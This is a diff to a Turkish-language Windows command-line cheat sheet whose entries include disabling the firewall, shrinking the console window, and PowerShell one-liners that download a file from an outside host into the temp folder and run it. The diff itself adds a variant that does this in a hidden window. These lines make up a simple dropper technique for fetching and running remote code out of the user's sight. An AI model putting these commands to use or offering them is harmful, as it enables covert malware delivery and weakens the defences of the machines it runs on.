@@ -1,8 +1,6 @@
 # Komut Satırının Gücü
 
-## cmd (command shell)
-
-### Windows
+### cmd (command shell)
 
 + **Güvenlik duvarını devre dışı bırakma**
 
@@ -13,7 +11,7 @@
 `mode con:cols=14 lines=1`
 
 
-## powershell
+### powershell
 
 + **Dosya indirme**
 
@@ -22,3 +20,7 @@
 + **İndirilen dosyayı çalıştırma**
 
 `windows + r : powershell (new-object System.Net.WebClient).DownloadFile('http://besimaltinok.com/filename','%TEMP%\yenismi');Start-Process "%TEMP%\yenismi.exe"`
+
++ **İndirilen dosyayı çalıştırma (Gizli)**
+
+`powershell -windowstyle hidden (new-object System.Net.WebClient).DownloadFile('http://besimaltinok.com/eskismi','%TEMP%\yenismi.exe'); Start-Process "%TEMP%\yenismi.exe"`
